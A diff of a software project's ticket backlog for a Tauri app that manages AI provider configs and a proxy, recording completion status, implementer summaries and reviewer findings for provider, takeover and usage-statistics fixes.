 **Review notes.** Both lenses accept; evidence verified by both (existing-child branch mod.rs:4606-4612 merges only settings_config; to_*_provider copies the universal's sort_index/meta; save_provider UPDATE rewrites them). Confirmed all 27 ProviderMeta fields carry skip_serializing_if, so the JSON meta merge only lets set universal fields win. Took the design proposal (named merge_universal_child_meta helper + unit cases) and test plan. Priority P2 (design lens: only universal-provider users who customize children are hit) but value 4 (evidence lens: silent loss of usage scripts, api_format, cost multiplier, limits, drag order).
 
+**Implementation outcome.** done, ported to the integration branch (review approved) — batch C09p; commits 71b93c1.
+
+- Implementer: Re-implemented on the current table-driven UNIVERSAL_CHILD_APPS loop in sync_universal_to_apps: the existing-child branch now calls merge_existing_universal_child, which merges settings_config, keeps sort_index and created_at, and merges meta field by field through merge_universal_child_meta. New integration tests reuse the existing universal_test_provider/upsert_and_sync_universal helpers and cover limitDailyUsd/limitMonthlyUsd (scope amendment), a usage script, apiFormat, costMultiplier and a created_at that stays put when the universal provider's own created_at changes; the 4-case unit tests are in the services::provider test module.
+- Reviewer: None. merge_existing_universal_child keeps the existing settings_config merge, sort_index, created_at (existing.or(universal)) and the field-wise meta merge. merge_universal_child_meta matches the spec: the None cases short-circuit; when both sides exist they go through to_value and merge_json, with a warn and the existing value kept if serde fails. I checked that every ProviderMeta field has skip_serializing_if (Option::is_none or HashMap::is_empty), so unset universal fields cannot clobber the child. is_current and in_failover_queue are still preserved by save_provider's UPDATE. New children are unchanged. The integration tests assert sort_index, created_at (the universal created_at is changed to 9999 during the test), apiFormat, costMultiplier, limitDailyUsd/limitMonthlyUsd, the usage script, codexFastMode on the codex child and the new base URL in settings_config. The universal-meta override test passes, and the unit tests cover all 4 cases.
+
 #### SVP2-04
 
 **Capture in-app Claude settings edits into the common config snippet before a takeover hot switch rewrites settings.json**
 
 - Type: fix · Priority: P2 · Effort: M · Review value 3/5, confidence 3/5 (evidence lens: accept, design lens: accept)
 - Reissued from phase-1 backlog ticket SVP-11
-- Batch: C08 (L3_svp) · Status: planned
+- Batch: C08 (L3_svp) · Status: done (review approved)
 - Files: `src-tauri/src/services/proxy.rs`, `src-tauri/src/services/provider/mod.rs`
 
 **Problem.** In normal mode switch_normal captures what the user changed inside Claude Code before switching away: `Self::sync_common_config_snippet_from_live(state, &app_type, &current_provider, &live_config, &mut result);` (services/provider/mod.rs:3183-3196; rationale in the doc at 3528-3551). The takeover hot-switch path has no equivalent: hot_switch_provider_inner's prepare block (services/proxy.rs:2587-2597) calls update_live_backup_from_provider_inner and then sync_claude_live_from_provider_while_proxy_active, which builds settings purely from the target (`self.claude_provider_with_effective_settings(provider)?` ... `self.write_claude_live(&effective_settings)?`, proxy.rs:341-356) and overwrites ~/.claude/settings.json. Anything Claude Code wrote while the proxy was active (`enabledPlugins` from /plugin, hooks, permissions) is dropped on every hot switch, including automatic failover switches (proxy/failover_switch.rs:104).
@@ -750,12 +1001,17 @@ Non-goals: config-dir changes for Codex/Gemini/Grok whose new live has no placeh
 
 **Review notes.** Both lenses accept with identical evidence: switch_normal captures live into the snippet (mod.rs:3183-3196) but the takeover hot switch (also automatic failover via failover_switch.rs:104) rebuilds Claude live from target+snippet only (proxy.rs:341-356, prepare block 2587-2597). Re-checked that logical_target_changed exists (proxy.rs:2554) and that the takeover projection only injects keys the extractor strips (base URL, CLAUDE_MODEL_OVERRIDE_ENV_KEYS, token keys). Took the design text (gate on logical_target_changed + existing previous row, read live before the prepare block, log warnings, backup assertion, rollback semantics).
 
+**Implementation outcome.** done (review approved) — batch C08; commits 9ed3e75.
+
+- Implementer: The snippet sync is now a free function, pub(crate) sync_common_config_snippet_from_live_db(db, app_type, provider, live) -> Option<String>; the switch_normal wrapper still pushes the warning into SwitchResult. The Claude hot switch calls a new ProxyService::sync_claude_common_config_from_live before the prepare block, only when should_sync_backup && logical_target_changed and the previous provider row exists, and it logs any warning. Added the 3 planned tests; the main test was confirmed to fail with the capture call disabled.
+- Reviewer: No blocking defects. Checked the following. (1) sync_common_config_snippet_from_live_db is a straight extraction of the old method. It keeps the Claude/Codex scope, the commonConfigEnabled==Some(true) opt-in, the cleared-snippet gate, the unchanged-skip check and the warning code. The switch_normal wrapper still pushes the warning into SwitchResult. (2) The hot switch captures only when the app is Claude, should_sync_backup and logical_target_changed all hold, and the previous provider row exists. This runs after the target and official checks and before the prepare block, under the switch lock the caller already holds, and read errors are ignored. (3) Leak check against apply_claude_takeover_fields: the extractor removes the proxy URL (ANTHROPIC_BASE_URL), every injected model alias and *_MODEL_NAME, CLAUDE_CODE_SUBAGENT_MODEL, and the PROXY_MANAGED token keys (all match is_sensitive_config_key). The takeover adds no top-level keys. (4) The rollback path re-syncs live from the previous provider with the refreshed snippet, so a failed hot switch now also keeps the in-app edits. (5) The three planned tests exist and assert the behaviour: live, snippet and backup keep enabledPlugins and the restore keeps it too; the opted-out and cleared cases leave the snippet unchanged; and a same-provider re-align does not touch the snippet. Edge case worth noting, not a defect: the takeover projection strips the legacy ANTHROPIC_SMALL_FAST_MODEL key, so if a user's snippet carries it, the key is dropped on capture. It is a model key that should not be shared anyway. Takeover still has no per-provider backfill, a pre-existing gap outside this ticket's scope.
+
 #### SVP2-08
 
 **Run provider mutation commands on the blocking pool instead of the UI main thread**
 
 - Type: perf · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: revise)
-- Batch: C09 (L3_svp) · Status: planned
+- Batch: C09 (L3_svp) · Status: done, ported to the integration branch (review approved)
 - Files: `src-tauri/src/commands/provider.rs`
 
 **Problem.** In Tauri 2, commands declared without `async` run on the main (UI) thread (the project documents this at commands/usage.rs:1-5). add_provider (commands/provider.rs:38), update_provider (50), delete_provider (62), remove_provider_from_live_config (74), switch_provider (103), import_default_config (149), update_providers_sort_order (770), upsert/delete/sync_universal_provider (815/830/844) and import_opencode_providers_from_live (859) are all sync. They do multi-file I/O: a normal Claude switch backfills live, writes settings.json and re-projects MCP into ~/.claude.json (services/provider/mod.rs:3313-3318), which Claude Code grows to several MB; Codex switches write auth.json + config.toml + model catalog. Under takeover they also block on the per-app switch lock (`futures::executor::block_on`, services/proxy.rs:582-591) while a failover hot switch holds it. The window freezes meanwhile. The tray already runs ProviderService::switch on spawn_blocking (tray.rs:491-495), and phase 1 moved usage/skill/session/import commands off the UI thread (commands/usage.rs run_db, skill.rs:64, import_export.rs:26-206).
@@ -778,12 +1034,17 @@ Lock order: PROVIDER_COMMAND_LOCK -> per-app switch lock; services never take PR
 
 **Review notes.** Evidence lens accept, design lens revise; facts agree (listed commands are sync `pub fn` and run on the main thread, AppState clone is shallow and shares switch locks, block_on inside spawn_blocking is the tray's existing pattern). Took the design addition of a static PROVIDER_COMMAND_LOCK: moving the commands off the main thread removes their implicit serialization, which would expose update_sort_order's full-row snapshot writes and additive-app read-modify-writes to lost updates; services never take that lock, so no inversion. Checked that none of the converted commands calls another converted command inside the closure (no re-lock).
 
+**Implementation outcome.** done, ported to the integration branch (review approved) — batch C09p; commits c47cd06.
+
+- Implementer: Ported 952f897: the 11 listed commands are now async and run through run_provider_blocking (spawn_blocking with a shallow AppState clone, static PROVIDER_COMMAND_LOCK, poison recovery, JoinError/panic mapped to Err), with 3 tests for return/error mapping, panic and serialization. The old store.rs derive(Clone) hunk was dropped because AppState is already Clone. sync_universal_provider was fixed to keep emitting universal-provider-synced on Err too, which the old diff's `?` would have broken.
+- Reviewer: None blocking. All 11 listed commands are async and route their service call through run_provider_blocking, which does a shallow AppState clone (AppState is #[derive(Clone)] over Arc and ProxyService and shares the switch locks) and runs on spawn_blocking under a static std Mutex with poison recovery. AppError maps via to_string(). The old Into<String> on import_default_config is identical because it is implemented as to_string(). JoinError and panics become Err('后台任务失败: ...'), and the release profile uses panic=unwind, so this mapping also works in release builds. sync_universal_provider still emits on Err; upsert and delete emit only on success, as before. Parameter names, types and return types are unchanged. Read commands are still sync. Services never take PROVIDER_COMMAND_LOCK, and none of the closures needs the main thread (futures::executor::block_on on the switch lock is the same pattern the tray already uses). The 3 run_provider_blocking tests are meaningful: the serialization test would fail without the lock. Residual note, not a defect: the still-sync mutators add_custom_endpoint and remove_custom_endpoint are no longer serialized against the converted commands by the main thread. That is per spec, and save_provider's UPDATE does not touch provider_endpoints.
+
 #### SVP2-15
 
 **Detect takeover drift (live config no longer routed to the proxy) and offer a one-click re-apply in the takeover toggle**
 
 - Type: feature · Priority: P2 · Effort: M · Review value 3/5, confidence 3/5 (evidence lens: accept, design lens: revise)
-- Batch: C38 (final) · Status: planned
+- Batch: C38 (final) · Status: done (review added fixes)
 - Files: `src-tauri/src/services/proxy.rs`, `src-tauri/src/commands/proxy.rs`, `src-tauri/src/lib.rs`, `src/types/proxy.ts`, `src/lib/api/proxy.ts`, `src/hooks/useTakeoverHealth.ts (new)`, `src/components/proxy/ProxyToggle.tsx`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/msw/handlers.ts`, `tests/components/ProxyToggle.test.tsx (new)`
 
 **Problem.** When another tool (or the user, or the CLI itself) rewrites ~/.claude/settings.json, ~/.codex/config.toml, ~/.gemini/.env or the Grok config while takeover is on, the app silently stops routing through the proxy, but the UI still shows it as taken over: get_takeover_status only reports the DB `enabled` flags (services/proxy.rs:777-819) and ProxyToggle only distinguishes active / 'enabled but server not running' / inactive (src/components/proxy/ProxyToggle.tsx:33, 46-61). The backend already knows how to check: live_takeover_matches_current_proxy (proxy.rs:2104-2157) compares each app's live base URL with the running proxy URL, and set_takeover_for_app(app, true) already rebuilds a mismatched takeover (proxy.rs:837-868) - but it is only used internally. No 'drift'/'health' command or UI exists (grep finds none).
@@ -805,13 +1066,18 @@ Frontend: `AppTakeoverHealth` type in src/types/proxy.ts ({ appType: string; ena
 
 **Review notes.** Evidence lens accept, design lens revise; facts agree (no drift/health command or UI exists; get_takeover_status reports DB flags only; live_takeover_matches_current_proxy proxy.rs:2104-2157 and the rebuild-on-mismatch path 837-873 already exist). Took the design proposal: dropped the unused has_backup field, separate useTakeoverHealth hook to avoid FEA2-03's useProxyStatus rewrite, exact UI/i18n keys (proxy.takeover.tooltip.drifted fits the existing tooltip object), default MSW handler. M-sized cross-stack feature.
 
+**Implementation outcome.** done (review added fixes) — batch C38; commits bbddb69; review fixes a07f36e.
+
+- Implementer: Added AppTakeoverHealth plus ProxyService::get_takeover_health, which is read-only, takes no locks and reuses live_takeover_matches_current_proxy. Also added the get_proxy_takeover_health command (registered in lib.rs), proxyApi.getTakeoverHealth, a new useTakeoverHealth hook (30 s poll and refetch on focus, only while the proxy runs), and the ProxyToggle drift UI: amber icon, drift tooltip and a RotateCcw re-apply button, with i18n in 4 locales, a default MSW handler, 2 Rust tests and 4 vitest tests. One deviation from the spec: the ["proxyTakeoverHealth"] refresh happens in the onSuccess of both takeover mutations (useProxyStatus and lib/query/proxy.ts) instead of inside ProxyToggle, so takeover changes made from the settings ProxyPanel also refresh it.
+- Reviewer: The core implementation is correct and meets every acceptance criterion. get_takeover_health is read-only and takes no switch locks. It reuses live_takeover_matches_current_proxy, so detection matches the idempotency check in set_takeover_for_app, including the Codex official route. drifted is computed as enabled && running && !live_routed. The command is registered, and the API wrapper, type, hook, i18n keys in all four locales, MSW default, 2 Rust tests and 4 vitest tests are all real and non-tautological. The implementer's deviation is an improvement: invalidation happens in the onSuccess of both takeover mutations, so changes from ProxyPanel also refresh the indicator. One defect fixed: the tray's Auto mode calls set_takeover_for_app(app, true), which rebuilds a drifted takeover, then emits proxy-flags-changed. useProxyFlagsBridge did not invalidate ["proxyTakeoverHealth"], so the main window kept the amber warning and the re-apply button for up to 30 s. TanStack v5 only refetches on visibilitychange, so focusing a window that stayed visible does not refresh it. I added the invalidation, updated the bridge test (call counts 5 to 6, key asserted) and updated the hook's doc comment. Checked with no change needed: profile-applied only ever disables takeover, and the takeoverEnabled guard already hides drift in that case.
+
 #### SVP2-12
 
 **Remove dead provider code: unused icon map module, ProviderService::extract_credentials and the non-persisting update_endpoint_last_used command chain**
 
 - Type: refactor · Priority: P3 · Effort: S · Review value 2/5, confidence 5/5 (evidence lens: accept, design lens: revise)
 - Reissued from phase-1 backlog ticket SVP-18
-- Batch: C09 (L3_svp) · Status: planned
+- Batch: C09 (L3_svp) · Status: done, ported to the integration branch (review approved)
 - Files: `src-tauri/src/provider_defaults.rs`, `src-tauri/src/lib.rs`, `src-tauri/src/services/provider/mod.rs`, `src-tauri/src/services/provider/endpoints.rs`, `src-tauri/src/commands/provider.rs`, `src/lib/api/vscode.ts`, `src-tauri/src/commands/global_proxy.rs (fallback step only)`, `src/lib/api/globalProxy.ts (fallback step only)`
 
 **Problem.** (a) provider_defaults.rs (238 lines) is entirely `#[allow(dead_code)]` (DEFAULT_PROVIDER_ICONS, infer_provider_icon); nothing references it besides `mod provider_defaults;` (lib.rs:31). (b) ProviderService::extract_credentials (services/provider/mod.rs:4207-4419, ~210 lines, `#[allow(dead_code)]`, the only Regex user in this file, import at mod.rs:11) is called only by its own test (mod.rs:871-888). (c) update_endpoint_last_used (services/provider/endpoints.rs:70-90, wrapper mod.rs:4010-4018, command commands/provider.rs:757-768, registered lib.rs:1368) cannot work: provider_endpoints has no last_used column, get_all_providers always yields `last_used: None` (dao/providers.rs:85-89) and save_provider's update path drops custom_endpoints (providers.rs:186-187), so it only rewrites the whole provider row; its wrapper updateEndpointLastUsed (src/lib/api/vscode.ts:61-70) has no callers. (d) get_upstream_proxy_status (commands/global_proxy.rs:160-180, registered lib.rs:1542) returns the raw upstream proxy URL including credentials over IPC (phase-1 known follow-up) and has no consumer: its wrapper getUpstreamProxyStatus / interface UpstreamProxyStatus (src/lib/api/globalProxy.ts:21-26, 74-76) are unused. Its deletion is owned by QA2-02; it is listed here only as a fallback (absorbed from the rejected SVP2-06).
@@ -836,13 +1102,18 @@ If grep finds any caller of an item, keep that item and note it. (The update_pro
 
 **Review notes.** Both lenses verified every dead item (provider_defaults only referenced by lib.rs:31; extract_credentials only by its test; update_endpoint_last_used cannot persist last_used and its wrapper has no caller). Design lens also absorbed SVP2-06's get_upstream_proxy_status deletion; QA2-02 (QA area) deletes the same command with nine others, so to keep exactly one owner it is a fallback step here, skipped when QA2-02 is selected. Dropped the FEA2-14 coordination text because the reconciled FEA review rejected FEA2-14. extract_credentials line corrected to 4207 (#[allow(dead_code)] line).
 
+**Implementation outcome.** done, ported to the integration branch (review approved) — batch C09p; commits b3bfccb.
+
+- Implementer: Ported 4f92be5: deleted provider_defaults.rs (resolved a modify/delete conflict, since phase 1 had only switched it to LazyLock and it was still dead), ProviderService::extract_credentials with its test and the regex import, and the update_endpoint_last_used chain (service, wrapper, command, handler entry, vscodeApi.updateEndpointLastUsed). Also renamed the provider.rs test universal_provider_to_gemini_provider_defaults_model to ..._uses_default_model so the acceptance rg returns only grok_config::extract_credentials; step 4 (get_upstream_proxy_status) was skipped per the scope amendment, and ALLOW_UNINVOKED does not exist yet because QA2-02 is not merged.
+- Reviewer: None. provider_defaults.rs and its mod line are gone. ProviderService::extract_credentials, its test and the regex import are deleted. The whole update_endpoint_last_used chain is removed: endpoints.rs fn plus now_millis and the SystemTime import, the service wrapper, the command, the generate_handler! entry and vscodeApi.updateEndpointLastUsed. The acceptance rg returns only grok_config::extract_credentials, which still has 4 callers. The provider.rs test rename (..._defaults_model -> ..._uses_default_model) was needed for the rg to return nothing. Skipping step 4 (get_upstream_proxy_status) is justified by the scope amendment because QA2-02 owns it. ALLOW_UNINVOKED does not exist yet. IPC contract and reachability vitest suites pass.
+
 #### SVP2-14
 
 **Split services/provider/mod.rs: move the 2.4K-line inline test module out and extract common-config, validation and universal-provider submodules**
 
 - Type: refactor · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: accept)
 - Reissued from phase-1 backlog ticket SVP-17
-- Batch: C34 (final) · Status: planned
+- Batch: C34 (final) · Status: done (review approved)
 - Files: `src-tauri/src/services/provider/mod.rs`, `src-tauri/src/services/provider/tests.rs`, `src-tauri/src/services/provider/common_config.rs`, `src-tauri/src/services/provider/validation.rs`, `src-tauri/src/services/provider/universal.rs`
 - Depends on: SVP2-01, SVP2-03, SVP2-04, SVP2-05, SVP2-07, SVP2-09, SVP2-12
 
@@ -863,13 +1134,18 @@ If grep finds any caller of an item, keep that item and note it. (The update_pro
 
 **Review notes.** Both lenses accept with the same layout evidence (tests 115-2538, common-config 3455-3963, validation 4079-4207, extract_credentials 4207-4419 removed by SVP2-12, universal 4494-4684). Took the design's tightened acceptance (pub(super)/use lines allowed, re-exports unchanged). Dependencies cover every SVP ticket editing provider/mod.rs.
 
+**Implementation outcome.** done (review approved) — batch C34; commits fa1ce22.
+
+- Implementer: Split src-tauri/src/services/provider/mod.rs from 4,627 lines to 982. The code moved into tests.rs (`#[cfg(test)] mod tests;`, same test paths), common_config.rs, validation.rs and universal.rs, and the only other changes are module/use lines, pub(super) on cross-file helpers, short module docs and rustfmt re-wrapping of test lines after the one-level dedent. The crate paths of sync_common_config_snippet_from_live_db and normalize_claude_models_in_value stay the same via pub(crate) re-exports in mod.rs, and the public re-exports are unchanged.
+- Reviewer: None. I checked that this is a pure move by writing a syn-based comparator (scratchpad /tmp/claude-0/s/150486022935/scratchpad/c34/cmp). It parses the old mod.rs and the new mod.rs, common_config.rs, validation.rs, universal.rs and tests.rs, then compares every fn, impl method, const, type alias and struct by token stream, with visibility ignored. String literals are compared as raw source text. 129 of 136 item keys are identical. The 7 that differ are: rustfmt trailing commas in 2 fn signatures and 1 call, the expected use/mod lines, the inline mod tests becoming `#[cfg(test)] mod tests;`, and codex_settings, where backslash-continued lines inside a format! string were re-indented. Rust skips the leading whitespace after a backslash continuation, so the string's value is unchanged. The other multi-line TOML/JSON fixture literals are byte-identical. All non-doc comments survive: the comment multiset only drops the `// ===` Universal section banner, which became the //! doc in universal.rs, and gains 3 module docs. Each item went to the file the proposal names. Items made pub(super) are each used from another file: normalize_provider_if_claude, normalize_usage_script_credential_overrides and validate_provider_settings from mod.rs; sync_common_config_snippet_from_live from switch_normal; extract_claude/codex_common_config, universal_child_id and merge_universal_child_meta from tests.rs. Public API is unchanged: ProviderService methods keep their pub, the mod.rs re-exports are untouched, and `pub(crate) use` keeps crate::services::provider::{sync_common_config_snippet_from_live_db (used by proxy.rs), normalize_claude_models_in_value (used by live.rs)}. mod.rs is now 982 lines (limit ~1,200). The macOS/Windows-only test code cannot be compiled on Linux, so I checked it by hand. It only uses names still in scope: ProviderMeta and ClaudeDesktopMode/Route are imported explicitly, HashMap is fully qualified, and Value/AppType/Provider come from mod.rs. No source or doc comments point at moved line numbers; only historical CHANGELOG and roadmap entries mention mod.rs. No other files were touched.
+
 #### SVP2-09
 
 **Persist provider drag-sort with one targeted UPDATE transaction instead of full-row rewrites of every provider**
 
 - Type: perf · Priority: P3 · Effort: S · Review value 2/5, confidence 4/5 (evidence lens: accept, design lens: accept)
 - Reissued from phase-1 backlog ticket SVP-14
-- Batch: C09 (L3_svp) · Status: planned
+- Batch: C09 (L3_svp) · Status: done, ported to the integration branch (review approved)
 - Files: `src-tauri/src/services/provider/mod.rs`, `src-tauri/src/database/dao/providers.rs`, `src-tauri/src/database/tests.rs`
 
 **Problem.** update_sort_order (services/provider/mod.rs:4020-4035) loads all providers (get_all_providers, N+1 endpoint queries) and calls `state.db.save_provider(app_type.as_str(), provider)?` for every entry; src/hooks/useDragSort.ts sends every provider on each drop. save_provider (dao/providers.rs:180-279) opens a transaction, SELECTs and rewrites the whole row from the snapshot, so a concurrent settings_config change (proxy token sync via update_provider_settings_config, backfill) is lost, a row whose settings_config failed to parse was loaded as `serde_json::from_str(..).unwrap_or(serde_json::Value::Null)` (providers.rs:46-47) and is written back as `null` (destroying it), and a mid-way error leaves the order half-applied.
@@ -890,6 +1166,11 @@ If grep finds any caller of an item, keep that item and note it. (The update_pro
 
 **Review notes.** Both lenses accept with the same evidence (update_sort_order mod.rs:4020-4035 full-row save_provider per entry; unparsable settings_config read as Null and written back, providers.rs:46-47; per-entry transactions leave a partial order). Took the design's tightened acceptance (other app_type untouched, Ok(true) return) and named tests. Small, safe, modest value.
 
+**Implementation outcome.** done, ported to the integration branch (review approved) — batch C09p; commits aeaf111.
+
+- Implementer: Ported 2753c2c: Database::update_sort_indices (one transaction, one prepared sort_index-only UPDATE per item) is now used by update_sort_order, which still returns Ok(true). The only conflict was in database/tests.rs, where both test sets were kept (CFG2-11 permission tests and update_sort_indices_applies_order / keeps_row_bytes / ignores_unknown_and_other_app); the service-level ordering test was also kept.
+- Reviewer: None. Database::update_sort_indices runs one transaction with one prepared UPDATE of sort_index only, WHERE id AND app_type, and any error rolls the whole thing back. update_sort_order no longer calls get_all_providers or save_provider and still returns Ok(true). The DAO tests check the applied order, that raw settings_config and meta bytes are unchanged (including an invalid-JSON row), and that unknown ids and other app types are left alone. The service-level ordering test, which includes an unknown id, passes.
+
 ### DB — Database & usage statistics
 
 #### DB2-07
@@ -897,7 +1178,7 @@ If grep finds any caller of an item, keep that item and note it. (The update_pro
 **Stop session-log importers from re-importing usage for days that were already rolled up (Gemini/OpenCode resumed sessions, lost cursors) and sync before the first startup prune**
 
 - Type: fix · Priority: P1 · Effort: M · Review value 4/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C13 (L4_usage) · Status: planned
+- Batch: C13 (L4_usage) · Status: done (review added fixes)
 - Files: `src-tauri/src/services/usage_stats.rs`, `src-tauri/src/services/session_usage.rs`, `src-tauri/src/services/session_usage_codex.rs`, `src-tauri/src/services/session_usage_gemini.rs`, `src-tauri/src/services/session_usage_opencode.rs`, `src-tauri/src/database/mod.rs`, `src-tauri/src/database/backup.rs (tests only)`, `src-tauri/src/lib.rs`
 
 **Problem.** Session importers deduplicate only against rows that still exist in proxy_request_logs: proxy_request_id_exists (usage_stats.rs:413-420), find_existing_row and has_matching_proxy_usage_log (:422-467). rollup_and_prune deletes every detail row older than the retention cutoff (`DELETE FROM proxy_request_logs WHERE created_at < ?1`, dao/usage_rollup.rs:176-178) after adding them to usage_daily_rollups, and a later aggregation adds any newly inserted old rows on top of the existing rollup (`COALESCE(old.request_count, 0) + new_req`, :133). Consequences:
@@ -928,12 +1209,17 @@ Startup order makes any fix fragile: Database::init runs rollup_and_prune before
 
 **Review notes.** Both lenses widened the ticket to the routine trigger (Gemini/OpenCode re-read whole sessions; dedup only against surviving rows) but proposed different fixes. Checked the code: the evidence lens's rule (b) (rollup check scoped to the placeholder provider) still double-counts cursor-loss rows that were deduped against a since-pruned proxy row (only the proxy provider has that day's rollup; rollup uses effective_usage_log_filter), and its 'created_at < prune_cutoff' gate breaks after a retention increase (rolled-up days inside the window). Chose the design lens's (date, app_type) check plus the startup-order fix (sync before the first prune), which makes the offline-gap case correct; kept the evidence lens's correction that Database::init must keep its incremental_vacuum and that the init test needs an on-disk CC_SWITCH_TEST_HOME DB. P1: permanent, repeating accounting inflation.
 
+**Implementation outcome.** done (review added fixes) — batch C13; commits d0480c0; review fixes e2bd1be.
+
+- Implementer: Added session_day_already_rolled_up, a primary-key search on (date, app_type). It is called from should_skip_session_insert for Codex and OpenCode and from the new-row branch for Claude and Gemini. Database::init no longer prunes, and the startup periodic_backup_if_needed now runs after the initial session sync in lib.rs. OpenCode sync was split into sync_opencode_db(db, path) so a test can pass a fixture database. Extra fix: execute_batch("PRAGMA incremental_vacuum") ran only one step and so freed only one page; run_incremental_vacuum now runs it to completion, in both init and the periodic path. The skip summary is logged at debug level once per synced file (once per database for OpenCode), not once per whole pass.
+- Reviewer: Logic is correct. The (date, app_type) EXISTS lookup uses the same date(...,'unixepoch','localtime') bucketing as rollup_and_prune, whose cutoff is at local midnight, so a rolled-up day has no detail rows left. It is not limited to the importer's provider or the retention cutoff. It runs after the request_id/existing-row check and before proxy fingerprint dedup, and the snapshot-update path is unchanged. Database::init no longer prunes but still vacuums. The startup periodic_backup_if_needed runs after the initial session sync, and that sync task always starts. Every planned test exists and would fail on BASE. Extra change by the implementer, verified and accepted: rusqlite 0.31 execute_batch steps a statement only once, so PRAGMA incremental_vacuum freed a single page; run_incremental_vacuum now runs it to completion. One fix: the pre-prune backfill comment in dao/usage_rollup.rs still described the old startup order (init pruned before the startup backfill). Rewrote it to give the reasons that still hold. Known limitation, not fixed: if the daily maintenance prune runs between two chunks of a first-time import of a large file with old history, later rows from a just-rolled-up day are skipped (under-counted). This is narrow and falls within the ticket's accepted under-count risk. Minor deviation: the skip summary is a debug log per file, or per OpenCode database, rather than per pass.
+
 #### DB2-08
 
 **Normalize user-entered model pricing ids so custom prices actually match usage rows**
 
 - Type: fix · Priority: P1 · Effort: M · Review value 4/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C12 (L4_usage) · Status: planned
+- Batch: C12 (L4_usage) · Status: done (review added fixes)
 - Files: `src-tauri/src/services/usage_stats.rs`, `src-tauri/src/database/dao/model_pricing.rs`, `src-tauri/src/database/schema.rs (one call in ensure_model_pricing_seeded_on_conn)`, `src-tauri/src/commands/usage.rs`, `src/components/usage/PricingEditModal.tsx`, `tests/components/PricingEditModal.test.tsx`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`
 
 **Problem.** Cost lookup only ever queries normalized ids: model_pricing_candidates starts from clean_model_id_for_pricing (usage_stats.rs:2154-2155), which keeps the segment after the last '/', drops the ':' suffix, maps '@' to '-', lowercases and strips [1m] (:2191-2206); query_model_pricing_exact then uses a case-sensitive `WHERE model_id = ?1` (:2105-2126) on a plain TEXT PRIMARY KEY without COLLATE NOCASE (schema.rs:237-243). The save path stores the id raw: update_model_pricing only trims it (`let model_id = model_id.trim().to_string();` commands/usage.rs:227) and upsert_model_pricing inserts it unchanged (dao/model_pricing.rs:95-133). PricingEditModal sends `modelId: isNew ? formData.modelId : model.modelId` (src/components/usage/PricingEditModal.tsx:67). Only the models.dev picker normalizes (normalizeModelIdForPricing, ModelsDevPickerDialog.tsx:76), and its own comment says raw-stored ids never match (:72-75). A user who types 'GPT-5.5-Custom', 'MiniMax-M2', 'openrouter/qwen/qwen3-max' or 'claude-sonnet-5@20260101' gets a row that silently prices nothing: requests stay at $0 and the targeted backfill after saving (commands/usage.rs:274-276) finds nothing. Separately, the prefix lookup builds `let pattern = format!("{model_id}-%");` (usage_stats.rs:2132) without escaping, so '_' and '%' act as LIKE wildcards once should_try_pricing_prefix_match (:2341-2370) lets a candidate through: 'gpt-4_1-mini' (family gpt-, two dashes) builds 'gpt-4_1-mini-%', which also matches a row 'gpt-4x1-mini-high'. (A candidate like 'qwen_max' never reaches the prefix query because it does not start with 'qwen-'.)
@@ -961,13 +1247,18 @@ Startup order makes any fix fragile: Database::init runs rollup_and_prune before
 
 **Review notes.** Both lenses verified normalized-only lookups vs raw storage (a real silent $0 bug for ids copied from provider docs). Merged: design lens's upsert-returns-stored-id, placeholder rejection and no-backfill-in-SAVEPOINT repair; evidence lens's facts (the 'qwen_max' LIKE example never reaches the prefix query, replaced with gpt-4_1-mini) and raw-row migration on edit. Changed one point both lenses proposed: delete_model_pricing stays exact-id, because adding the normalized form to its DELETE would remove (and tombstone) the normalized row when the user deletes a leftover raw duplicate.
 
+**Implementation outcome.** done (review added fixes) — batch C12; commits 9fe3d4e; review fixes da996ca.
+
+- Implementer: upsert_model_pricing now saves the normalized id and returns it. It rejects placeholder or empty ids with usage.modelIdRequired, deletes the raw/trimmed row in the same transaction (guarded by `model_id <> normalized`, so an untrimmed raw id is also migrated) and clears only the normalized id's tombstone. Other changes: ensure_model_pricing_seeded_on_conn renames raw stored ids inside its SAVEPOINT (one summary warning for conflicts/placeholder rows, no backfill); the prefix LIKE escapes \ % _; PricingEditModal shows the 'Will be saved as' hint, hidden when the normalized id is empty.
+- Reviewer: The implementation meets all acceptance criteria. upsert normalizes the id, rejects placeholder ids with usage.modelIdRequired, deletes the raw row in the same transaction and clears only the normalized id's tombstone. The startup repair runs inside the SAVEPOINT without a backfill, keeps the raw row on a conflict and is idempotent. The LIKE escape is correct: I confirmed prefix_lookup_escapes_like_wildcards fails when the escape is removed. The modal hint and all 4 locale keys are correct. One defect, fixed: the update_model_pricing command trimmed model_id before calling upsert_model_pricing. Because of that, editing a leftover untrimmed raw row (e.g. ' Baz-Y ' kept next to an existing 'baz-y' after the startup conflict) deleted only 'Baz-Y' and left the raw row as a permanent duplicate. The implementer's note claimed this case was handled, but that was true only at the DAO level. The command now passes the id as received, since the DAO already trims and normalizes. Minor issues, left as they are: the frontend normalizeModelIdForPricing uses Unicode toLowerCase and strips only one [1m] marker, while Rust uses to_ascii_lowercase and trim_end_matches. These differences predate this batch and only affect the hint text for non-ASCII or repeated-marker ids. The hint also shows for 'Unknown', which the backend then rejects.
+
 #### DB2-05
 
 **Write each session-log file's usage rows in one locked transaction (chunked) with cached pricing, and stop advancing cursors past failed inserts**
 
 - Type: perf · Priority: P1 · Effort: M · Review value 4/5, confidence 4/5 (evidence lens: revise, design lens: revise)
 - Reissued from phase-1 backlog ticket DB-07
-- Batch: C13 (L4_usage) · Status: planned
+- Batch: C13 (L4_usage) · Status: done (review approved)
 - Files: `src-tauri/src/services/session_usage.rs`, `src-tauri/src/services/session_usage_codex.rs`
 
